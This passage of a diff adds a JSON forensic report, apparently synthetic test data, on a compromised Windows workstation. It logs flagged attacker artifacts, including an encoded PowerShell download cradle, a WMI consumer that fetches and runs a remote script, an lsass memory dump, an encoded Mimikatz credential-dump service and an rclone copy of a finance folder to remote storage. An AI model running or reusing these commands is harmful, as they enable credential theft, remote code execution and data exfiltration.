+   "description": "Web server process spawned a shell: PID 4500 cmd.exe (parent w3wp.exe 1800) C:\\Windows\\System32\\cmd.exe cmd: cmd.exe /c whoami /all",
+   "severity": "critical"
+  },
+  {
+   "time": "2026-11-30T14:00:00+00:00",
+   "source": "process",
+   "description": "Flagged process started: cmd.exe (PID 4500)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T13:00:00+00:00",
+   "source": "EVT-007",
+   "description": "Service installed: PSEXESVC: %SystemRoot%\\PSEXESVC.exe (account LocalSystem)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T13:00:00+00:00",
+   "source": "EVT-007",
+   "description": "Service installed: x9: %COMSPEC% /c powershell -nop -enc dwBoAG8AYQBtAGkA (account LocalSystem)",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T12:00:00+00:00",
+   "source": "ACC-001",
+   "description": "Recently created or changed local account: svc_backup (S-1-5-21-1111-2222-3333-1005) enabled=True password_last_set=2026-11-30T12:00:00.0000000Z",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T12:00:00+00:00",
+   "source": "EVT-002",
+   "description": "Local user account created: WS01\\svc_backup created by alice",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T12:00:00+00:00",
+   "source": "EVT-003",
+   "description": "Member added to a privileged group: S-1-5-21-1111-2222-3333-1005 added to Administrators by alice",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T11:00:00+00:00",
+   "source": "task",
+   "description": "Task registered: \\Microsoft\\Windows\\UpdateOrchestrator\\SvcHelper (author Microsoft Corporation)",
+   "severity": null
+  },
+  {
+   "time": "2026-11-30T11:00:00+00:00",
+   "source": "TASK-001",
+   "description": "Scheduled task runs from a user-writable path or suspicious command: \\Microsoft\\Windows\\UpdateOrchestrator\\SvcHelper: C:\\ProgramData\\upd\\svc.exe --run",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T11:00:00+00:00",
+   "source": "TASK-003",
+   "description": "Task XML on disk but missing from the live Task Scheduler: \\Microsoft\\Windows\\UpdateOrchestrator\\SvcHelper: C:\\ProgramData\\upd\\svc.exe --run",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T10:00:00+00:00",
+   "source": "PROC-003",
+   "description": "Process name imitates a system process: PID 4400 scvhost.exe (parent services.exe 640) C:\\Windows\\scvhost.exe - resembles svchost.exe",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T10:00:00+00:00",
+   "source": "process",
+   "description": "Flagged process started: scvhost.exe (PID 4400)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T10:00:00+00:00",
+   "source": "TASK-001",
+   "description": "Scheduled task runs from a user-writable path or suspicious command: \\OneDriveUpdate: C:\\Users\\alice\\AppData\\Local\\Temp\\upd.exe -enc dwBoAG8AYQBtAGkA",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T10:00:00+00:00",
+   "source": "task",
+   "description": "Task registered: \\OneDriveUpdate (author ?)",
+   "severity": null
+  },
+  {
+   "time": "2026-11-30T10:00:00+00:00",
+   "source": "prefetch",
+   "description": "NOTEPAD.EXE last run (run count 9)",
+   "severity": null
+  },
+  {
+   "time": "2026-11-30T09:00:00+00:00",
+   "source": "PROC-001",
+   "description": "System process running from an unexpected path: PID 4300 svchost.exe (parent explorer.exe 2400) C:\\Users\\Public\\svchost.exe",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T09:00:00+00:00",
+   "source": "PROC-002",
+   "description": "System process with unexpected parent: PID 4300 svchost.exe (parent explorer.exe 2400) C:\\Users\\Public\\svchost.exe - expected parent: services.exe",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T09:00:00+00:00",
+   "source": "PROC-006",
+   "description": "Unsigned process running from a user-writable location: PID 4300 svchost.exe (parent explorer.exe 2400) C:\\Users\\Public\\svchost.exe signature=NotSigned",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T09:00:00+00:00",
+   "source": "process",
+   "description": "Flagged process started: svchost.exe (PID 4300)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T09:00:00+00:00",
+   "source": "NET-004",
+   "description": "Unsigned or user-writable process listening on all interfaces: svchost.exe (PID 4300) 0.0.0.0:8443 -> 0.0.0.0:0 [Listen] C:\\Users\\Public\\svchost.exe signature=NotSigned",
+   "severity": "low"
+  },
+  {
+   "time": "2026-11-30T09:00:00+00:00",
+   "source": "RUN-008",
+   "description": "Item in a Startup folder: alice: C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\run.vbs signature=UnknownError sha256=",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "PROC-004",
+   "description": "Office / document reader spawned a shell or LOLBin: PID 4200 powershell.exe (parent WINWORD.EXE 4100) C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe cmd: powershell.exe -nop -w hidden -enc SQBFAFgAIAAo",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "CMD-001",
+   "description": "PowerShell encoded command: PID 4200 powershell.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBh",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "CMD-003",
+   "description": "Hidden / non-interactive PowerShell: PID 4200 powershell.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBh",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "CMD-002",
+   "description": "PowerShell download cradle: PID 4200 powershell.exe: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBh",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "process",
+   "description": "Flagged process started: powershell.exe (PID 4200)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "NET-001",
+   "description": "LOLBin / script host with an external connection: powershell.exe (PID 4200) 10.0.0.5:50002 -> 203.0.113.50:443 [Established] C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "DEF-005",
+   "description": "Defender detection history: threat 2147725325 process=C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe user=WS01\\alice resources=file:_C:\\Users\\alice\\Downloads\\Invoice_2026.docm",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "EVT-009",
+   "description": "Defender detected malware: TrojanDownloader:O97M/Emotet.SS!MTB path=file:_C:\\Users\\alice\\Downloads\\Invoice_2026.docm process=C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE us",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "BRW-003",
+   "description": "Visit to tunnelling / paste / file-sharing service: alice/Chrome: https://pastebin.com/raw/Xy12Ab ()",
+   "severity": "low"
+  },
+  {
+   "time": "2026-11-30T08:00:00+00:00",
+   "source": "EZ-002",
+   "description": "Executable from a user-writable path ran (execution artifact): ShimCache: C:\\Users\\alice\\Downloads\\Invoice_2026_viewer.exe",
+   "severity": "low"
+  },
+  {
+   "time": "2026-11-30T07:55:00+00:00",
+   "source": "BRW-002",
+   "description": "Download from IP address or file-sharing site: alice/Chrome: C:\\Users\\alice\\Downloads\\Invoice_2026.docm <- http://203.0.113.50/Invoice_2026.docm",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T07:55:00+00:00",
+   "source": "download",
+   "description": "alice downloaded invoice_2026.docm from 203.0.113.50",
+   "severity": "low"
+  },
+  {
+   "time": "2026-11-30T07:00:00+00:00",
+   "source": "session",
+   "description": "Interactive logon session: WS01\\alice",
+   "severity": null
+  },
+  {
+   "time": "2026-11-30T04:06:00+00:00",
+   "source": "EVT-006",
+   "description": "Remote logon from an external IP address: WS01\\alice from 203.0.113.9 (logon type 10)",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T04:06:00+00:00",
+   "source": "logon",
+   "description": "RDP logon WS01\\alice from 203.0.113.9",
+   "severity": null
+  },
+  {
+   "time": "2026-11-30T04:06:00+00:00",
+   "source": "EVT-013",
+   "description": "RDP authentication accepted: WS01\\alice from 203.0.113.9",
+   "severity": "low"
+  },
+  {
+   "time": "2026-11-30T04:06:00+00:00",
+   "source": "EVT-006",
+   "description": "Remote logon from an external IP address: RDP WS01\\alice from 203.0.113.9",
+   "severity": "medium"
+  },
+  {
+   "time": "2026-11-30T04:06:00+00:00",
+   "source": "EVT-005",
+   "description": "Successful logon after brute force: WS01\\alice logged on from 203.0.113.9 (type 10) at 2026-11-30 04:06:00Z after a brute-force burst",
+   "severity": "critical"
+  },
+  {
+   "time": "2026-11-30T04:00:00+00:00",
+   "source": "EVT-004",
+   "description": "Password brute force: 14 failed logons from 203.0.113.9 within 10 min (14 total; users: administrator)",
+   "severity": "high"
+  },
+  {
+   "time": "2026-11-30T00:00:00+00:00",
+   "source": "software",
+   "description": "Software installed: AnyDesk 9.0.1",
+   "severity": null
+  },
+  {
+   "time": "2026-11-29T10:00:00+00:00",
+   "source": "download",
+   "description": "alice downloaded report.pdf from intranet.corp.example",
+   "severity": null
+  },
+  {
+   "time": "2026-03-10T00:00:00+00:00",
+   "source": "software",
+   "description": "Software installed: 7-Zip 24.08 (x64) 24.08",
+   "severity": null
+  },
+  {
+   "time": "2026-01-01T00:00:00+00:00",
+   "source": "software",
+   "description": "Software installed: Google Chrome 131.0",
+   "severity": null
+  }
+ ],
+ "sections": [
+  {
+   "key": "integrity",
+   "title": "Evidence integrity",
+   "columns": [
+    "Check",
+    "Result"
+   ],
+   "rows": [
+    [
+     "ZIP hash",
+     "input was a folder"
+    ],
+    [
+     "Files verified (SHA256 = manifest)",
+     "30"
+    ],
+    [
+     "Hash mismatches",
+     "0"
+    ],
+    [
+     "Missing files",
+     "0"
+    ],
+    [
+     "Manifest status 'collected'",
+     "30"
+    ],
+    [
+     "Manifest status 'failed'",
+     "1"
+    ]
+   ]
+  },
+  {
+   "key": "collection_failures",
+   "title": "Collection failures",
+   "columns": [
+    "Artifact",
+    "Status",
+    "Source",
+    "Error"
+   ],
+   "rows": [
+    [
+     "srum",
+     "failed",
+     "C:\\Windows\\System32\\sru\\SRUDB.dat",
+     "copy: sharing violation | vss: disabled | raw: disabled"
+    ]
+   ]
+  },
+  {
+   "key": "processes",
+   "title": "Running processes",
+   "columns": [
+    "PID",
+    "PPID",
+    "Parent",
+    "Name",
+    "Path",
+    "Command line",
+    "User",
+    "Start (UTC)",
+    "Signature",
+    "Signer",
+    "Flagged"
+   ],
+   "rows": [
+    [
+     "4500",
+     "1800",
+     "w3wp.exe",
+     "cmd.exe",
+     "C:\\Windows\\System32\\cmd.exe",
+     "cmd.exe /c whoami /all",
+     "IIS APPPOOL\\DefaultAppPool",
+     "2026-11-30T14:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     "yes"
+    ],
+    [
+     "4200",
+     "4100",
+     "WINWORD.EXE",
+     "powershell.exe",
+     "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMgAwADMALgAwAC4AMQAxADMALgA1ADAALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+     "WS01\\alice",
+     "2026-11-30T08:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     "yes"
+    ],
+    [
+     "4700",
+     "4200",
+     "powershell.exe",
+     "rclone.exe",
+     "C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe",
+     "rclone.exe copy C:\\Finance mega:loot",
+     "WS01\\alice",
+     "2026-12-01T07:00:00.0000000Z",
+     "NotSigned",
+     "",
+     "yes"
+    ],
+    [
+     "4600",
+     "4200",
+     "powershell.exe",
+     "rundll32.exe",
+     "C:\\Windows\\System32\\rundll32.exe",
+     "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 652 C:\\Users\\Public\\l.dmp full",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-30T15:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     "yes"
+    ],
+    [
+     "4400",
+     "640",
+     "services.exe",
+     "scvhost.exe",
+     "C:\\Windows\\scvhost.exe",
+     "C:\\Windows\\scvhost.exe",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-30T10:00:00.0000000Z",
+     "NotSigned",
+     "",
+     "yes"
+    ],
+    [
+     "4300",
+     "2400",
+     "explorer.exe",
+     "svchost.exe",
+     "C:\\Users\\Public\\svchost.exe",
+     "C:\\Users\\Public\\svchost.exe -k netsvcs",
+     "WS01\\alice",
+     "2026-11-30T09:00:00.0000000Z",
+     "NotSigned",
+     "",
+     "yes"
+    ],
+    [
+     "4800",
+     "640",
+     "services.exe",
+     "AnyDesk.exe",
+     "C:\\Program Files (x86)\\AnyDesk\\AnyDesk.exe",
+     "AnyDesk.exe --service",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=philandro Software GmbH",
+     ""
+    ],
+    [
+     "3100",
+     "2400",
+     "explorer.exe",
+     "chrome.exe",
+     "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+     "\"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe\"",
+     "WS01\\alice",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Google LLC",
+     ""
+    ],
+    [
+     "512",
+     "504",
+     "",
+     "csrss.exe",
+     "C:\\Windows\\System32\\csrss.exe",
+     "%SystemRoot%\\system32\\csrss.exe",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "2400",
+     "2380",
+     "",
+     "explorer.exe",
+     "C:\\Windows\\explorer.exe",
+     "C:\\Windows\\Explorer.EXE",
+     "WS01\\alice",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "652",
+     "600",
+     "wininit.exe",
+     "lsass.exe",
+     "C:\\Windows\\System32\\lsass.exe",
+     "C:\\Windows\\system32\\lsass.exe",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "3200",
+     "2400",
+     "explorer.exe",
+     "OneDrive.exe",
+     "C:\\Users\\alice\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe",
+     "OneDrive.exe /background",
+     "WS01\\alice",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "640",
+     "600",
+     "wininit.exe",
+     "services.exe",
+     "C:\\Windows\\System32\\services.exe",
+     "C:\\Windows\\system32\\services.exe",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "388",
+     "4",
+     "System",
+     "smss.exe",
+     "C:\\Windows\\System32\\smss.exe",
+     "\\SystemRoot\\System32\\smss.exe",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "800",
+     "640",
+     "services.exe",
+     "svchost.exe",
+     "C:\\Windows\\System32\\svchost.exe",
+     "C:\\Windows\\system32\\svchost.exe -k DcomLaunch",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "4",
+     "0",
+     "",
+     "System",
+     "",
+     "",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "1800",
+     "640",
+     "services.exe",
+     "w3wp.exe",
+     "C:\\Windows\\System32\\inetsrv\\w3wp.exe",
+     "w3wp.exe -ap DefaultAppPool",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "600",
+     "504",
+     "",
+     "wininit.exe",
+     "C:\\Windows\\System32\\wininit.exe",
+     "wininit.exe",
+     "NT AUTHORITY\\SYSTEM",
+     "2026-11-28T10:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ],
+    [
+     "4100",
+     "2400",
+     "explorer.exe",
+     "WINWORD.EXE",
+     "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+     "WINWORD.EXE /n C:\\Users\\alice\\Downloads\\Invoice_2026.docm",
+     "WS01\\alice",
+     "2026-11-30T08:00:00.0000000Z",
+     "Valid",
+     "CN=Microsoft Windows, O=Microsoft Corporation",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "external_connections",
+   "title": "Established external connections",
+   "columns": [
+    "Process",
+    "PID",
+    "Image",
+    "Remote",
+    "Local port",
+    "Created (UTC)"
+   ],
+   "rows": [
+    [
+     "chrome.exe",
+     "3100",
+     "C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe",
+     "142.250.1.1:443",
+     "50001",
+     "2026-12-01T10:00:00.0000000Z"
+    ],
+    [
+     "powershell.exe",
+     "4200",
+     "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "203.0.113.50:443",
+     "50002",
+     "2026-11-30T08:00:00.0000000Z"
+    ],
+    [
+     "rclone.exe",
+     "4700",
+     "C:\\Users\\alice\\AppData\\Roaming\\rc\\rclone.exe",
+     "198.51.100.7:4444",
+     "50003",
+     "2026-12-01T07:00:00.0000000Z"
+    ]
+   ]
+  },
+  {
+   "key": "dns_suspicious",
+   "title": "Suspicious DNS cache entries",
+   "columns": [
+    "Name",
+    "Data",
+    "Type",
+    "Matched"
+   ],
+   "rows": [
+    [
+     "fancy-cat-42.ngrok-free.app",
+     "198.51.100.20",
+     "A",
+     "ngrok-free.app"
+    ]
+   ]
+  },
+  {
+   "key": "top_remote",
+   "title": "Top external endpoints",
+   "columns": [
+    "Remote IP",
+    "Connections"
+   ],
+   "rows": [
+    [
+     "142.250.1.1",
+     "1"
+    ],
+    [
+     "203.0.113.50",
+     "1"
+    ],
+    [
+     "198.51.100.7",
+     "1"
+    ]
+   ]
+  },
+  {
+   "key": "services",
+   "title": "Services (non-Microsoft signer or flagged)",
+   "columns": [
+    "Name",
+    "Display name",
+    "State",
+    "Start",
+    "Account",
+    "Command",
+    "Signature",
+    "Signer",
+    "ServiceDll",
+    "Flagged"
+   ],
+   "rows": [
+    [
+     "NetSvcX",
+     "Network Helper",
+     "Running",
+     "Auto",
+     "LocalSystem",
+     "C:\\Windows\\system32\\svchost.exe -k netsvcs",
+     "Valid",
+     "CN=Microsoft Windows",
+     "C:\\Users\\Public\\netsvcx.dll",
+     "yes"
+    ],
+    [
+     "PSEXESVC2",
+     "PSEXESVC2",
+     "Stopped",
+     "Manual",
+     "LocalSystem",
+     "%COMSPEC% /c powershell -nop -enc SQBuAHYAbwBrAGUALQBNAGkAbQBpAGsAYQB0AHoAIAAtAEQAdQBtAHAAQwByAGUAZABzAA==",
+     "",
+     "",
+     "",
+     "yes"
+    ],
+    [
+     "UpdaterSvc",
+     "Windows Update Helper",
+     "Running",
+     "Auto",
+     "LocalSystem",
+     "C:\\ProgramData\\upd\\svc.exe",
+     "NotSigned",
+     "",
+     "",
+     "yes"
+    ],
+    [
+     "VendorAgent",
+     "Vendor Agent",
+     "Running",
+     "Auto",
+     "LocalSystem",
+     "C:\\Program Files\\Vendor Agent\\agent.exe -service",
+     "Valid",
+     "CN=Vendor Inc",
+     "",
+     "yes"
+    ]
+   ]
+  },
+  {
+   "key": "services_hidden",
+   "title": "Services in registry but not reported by the SCM",
+   "columns": [
+    "Name",
+    "ImagePath",
+    "Type",
+    "Start",
+    "Account"
+   ],
+   "rows": [
+    [
+     "GhostSvc",
+     "C:\\Windows\\Temp\\ghost.exe",
+     "16",
+     "2",
+     "LocalSystem"
+    ]
+   ]
+  },
+  {
+   "key": "drivers_flagged",
+   "title": "Flagged drivers",
+   "columns": [
+    "Name",
+    "State",
+    "Path",
+    "Signature",
+    "Signer",
+    "SHA256"
+   ],
+   "rows": [
+    [
+     "RTCore64",
+     "Running",
+     "C:\\Windows\\System32\\drivers\\RTCore64.sys",
+     "Valid",
+     "CN=Micro-Star International",
+     ""
+    ],
+    [
+     "kbd_flt",
+     "Running",
+     "C:\\Users\\Public\\kbdflt.sys",
+     "NotSigned",
+     "",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "tasks",
+   "title": "Scheduled tasks (non-Microsoft path or flagged)",
+   "columns": [
+    "Task",
+    "State",
+    "Author",
+    "Run as",
+    "Actions",
+    "Triggers",
+    "Registered",
+    "Last run",
+    "Flagged"
+   ],
+   "rows": [
+    [
+     "\\OneDriveUpdate",
+     "Ready",
+     "",
+     "SYSTEM",
+     "C:\\Users\\alice\\AppData\\Local\\Temp\\upd.exe -enc dwBoAG8AYQBtAGkA",
+     "",
+     "2026-11-30T10:00:00.0000000Z",
+     "",
+     "yes"
+    ]
+   ]
+  },
+  {
+   "key": "tasks_orphan",
+   "title": "Task XML files not present in the live Task Scheduler",
+   "columns": [
+    "Task",
+    "Author",
+    "Registered",
+    "Actions"
+   ],
+   "rows": [
+    [
+     "\\Microsoft\\Windows\\UpdateOrchestrator\\SvcHelper",
+     "Microsoft Corporation",
+     "2026-11-30T11:00:00.0000000Z",
+     "C:\\ProgramData\\upd\\svc.exe --run"
+    ]
+   ]
+  },
+  {
+   "key": "wmi",
+   "title": "WMI event subscriptions",
+   "columns": [
+    "Namespace",
+    "Base class",
+    "Class",
+    "Name",
+    "Creator SID",
+    "Details"
+   ],
+   "rows": [
+    [
+     "root\\subscription",
+     "__EventConsumer",
+     "NTEventLogEventConsumer",
+     "SCM Event Log Consumer",
+     "S-1-5-32-544",
+     "Name=SCM Event Log Consumer"
+    ],
+    [
+     "root\\subscription",
+     "__EventConsumer",
+     "CommandLineEventConsumer",
+     "SysUpd",
+     "S-1-5-21-1111-2222-3333-500",
+     "Name=SysUpd || CommandLineTemplate=powershell.exe -w hidden -c IEX(iwr http://203.0.113.50/w.ps1)"
+    ],
+    [
+     "root\\subscription",
+     "__EventFilter",
+     "__EventFilter",
+     "SysUpdFilter",
+     "",
+     "Query=SELECT * FROM __InstanceModificationEvent WITHIN 60"
+    ]
+   ]
+  },
+  {
+   "key": "autoruns",
+   "title": "Registry autostarts (Run keys + flagged entries)",
+   "columns": [
+    "Hive",
+    "Key",
+    "Value",
+    "Data",
+    "Flagged"
+   ],
+   "rows": [
+    [
+     "S-1-5-21-1111-2222-3333-1001",
+     "HKEY_USERS\\S-1-5-21-1111-2222-3333-1001\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+     "Updater",
+     "\"C:\\Users\\alice\\AppData\\Roaming\\upd.exe\" /silent",
+     "yes"
+    ],
+    [
+     "HKLM",
+     "HKLM\\...\\Image File Execution Options\\sethc.exe",
+     "Debugger",
+     "C:\\Windows\\System32\\cmd.exe",
+     "yes"
+    ],
+    [
+     "HKLM",
+     "HKLM\\...\\Winlogon",
+     "Shell",
+     "explorer.exe, C:\\ProgramData\\upd\\shell.exe",
+     "yes"
+    ],
+    [
+     "HKLM",
+     "HKLM\\SYSTEM\\CurrentControlSet\\Control\\Lsa",
+     "Security Packages",
+     "kerberos;msv1_0;mimilib",
+     "yes"
+    ],
+    [
+     "HKLM",
+     "HKEY_LOCAL_MACHINE\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run",
+     "SecurityHealth",
+     "%windir%\\system32\\SecurityHealthSystray.exe",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "startup_folders",
+   "title": "Startup folder items",
+   "columns": [
+    "Scope",
+    "Path",
+    "Size",
+    "Created",
+    "Modified",
+    "Signature",
+    "SHA256"
+   ],
+   "rows": [
+    [
+     "alice",
+     "C:\\Users\\alice\\AppData\\Roaming\\Microsoft\\Windows\\Start Menu\\Programs\\Startup\\run.vbs",
+     "512",
+     "2026-11-30T09:00:00.0000000Z",
+     "",
+     "UnknownError",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "local_users",
+   "title": "Local users",
+   "columns": [
+    "Name",
+    "SID",
+    "Enabled",
+    "Last logon",
+    "Password set",
+    "Pwd required",
+    "Description"
+   ],
+   "rows": [
+    [
+     "Administrator",
+     "S-1-5-21-1111-2222-3333-500",
+     "False",
+     "",
+     "2025-10-27T10:00:00.0000000Z",
+     "True",
+     ""
+    ],
+    [
+     "Guest",
+     "S-1-5-21-1111-2222-3333-501",
+     "True",
+     "",
+     "",
+     "False",
+     ""
+    ],
+    [
+     "alice",
+     "S-1-5-21-1111-2222-3333-1001",
+     "True",
+     "",
+     "2026-08-03T10:00:00.0000000Z",
+     "True",
+     ""
+    ],
+    [
+     "svc_backup",
+     "S-1-5-21-1111-2222-3333-1005",
+     "True",
+     "",
+     "2026-11-30T12:00:00.0000000Z",
+     "True",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "privileged_members",
+   "title": "Administrators / Remote Desktop Users members",
+   "columns": [
+    "Group",
+    "Member",
+    "SID",
+    "Class",
+    "Source"
+   ],
+   "rows": [
+    [
+     "Administrators",
+     "WS01\\Administrator",
+     "S-1-5-21-1111-2222-3333-500",
+     "User",
+     "Local"
+    ],
+    [
+     "Administrators",
+     "CORP\\Domain Admins",
+     "S-1-5-21-9-9-9-512",
+     "Group",
+     "ActiveDirectory"
+    ],
+    [
+     "Administrators",
+     "WS01\\svc_backup",
+     "S-1-5-21-1111-2222-3333-1005",
+     "User",
+     "Local"
+    ]
+   ]
+  },
+  {
+   "key": "sessions",
+   "title": "Logon sessions at collection time",
+   "columns": [
+    "Domain",
+    "User",
+    "Type",
+    "Auth",
+    "Start (UTC)"
+   ],
+   "rows": [
+    [
+     "WS01",
+     "alice",
+     "Interactive",
+     "Negotiate",
+     "2026-11-30T07:00:00.0000000Z"
+    ]
+   ]
+  },
+  {
+   "key": "defender_status",
+   "title": "Microsoft Defender status",
+   "columns": [
+    "Setting",
+    "Value"
+   ],
+   "rows": [
+    [
+     "AMRunningMode",
+     "Normal"
+    ],
+    [
+     "AntivirusEnabled",
+     "True"
+    ],
+    [
+     "RealTimeProtectionEnabled",
+     "False"
+    ],
+    [
+     "IsTamperProtected",
+     "False"
+    ],
+    [
+     "AntivirusSignatureLastUpdated",
+     "2026-11-30T10:00:00.0000000Z"
+    ]
+   ]
+  },
+  {
+   "key": "defender_exclusions",
+   "title": "Defender exclusions",
+   "columns": [
+    "Type",
+    "Value",
+    "Source",
+    "Assessment"
+   ],
+   "rows": [
+    [
+     "ExclusionPath",
+     "C:\\Users\\Public",
+     "Get-MpPreference",
+     "broad"
+    ],
+    [
+     "ExclusionPath",
+     "D:\\Builds\\Cache",
+     "Get-MpPreference",
+     ""
+    ]
+   ]
+  },
+  {
+   "key": "defender_detections",
+   "title": "Defender detections",
+   "columns": [
+    "Detected (UTC)",
+    "Threat ID",
+    "Threat name",
+    "Process",
+    "User",
+    "Resources",
+    "Action success"
+   ],
+   "rows": [
+    [
+     "2026-11-30T08:00:00.0000000Z",
+     "2147725325",
+     "TrojanDownloader:O97M/Emotet.SS!MTB",
+     "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "WS01\\alice",
+     "file:_C:\\Users\\alice\\Downloads\\Invoice_2026.docm",
+     "True"
+    ]
+   ]
+  },
+  {
+   "key": "hosts",
+   "title": "hosts file entries",
+   "columns": [
+    "Line",
+    "Address",
+    "Names"
+   ],
+   "rows": [
+    [
+     "4",
+     "0.0.0.0",
+     "wdcp.microsoft.com"
+    ],
+    [
+     "5",
+     "0.0.0.0",
+     "definitionupdates.microsoft.com"
+    ]
+   ]
+  },
+  {
+   "key": "software",
+   "title": "Installed software",
+   "columns": [
+    "Name",
+    "Version",
+    "Publisher",
+    "Install date",
+    "Location",
+    "Note"
+   ],
+   "rows": [
+    [
+     "AnyDesk",
+     "9.0.1",
+     "AnyDesk Software GmbH",
+     "20261130",
+     "",
+     "recent"
+    ],
+    [
+     "7-Zip 24.08 (x64)",
+     "24.08",
+     "Igor Pavlov",
+     "20260310",
+     "",
+     ""
+    ],
+    [
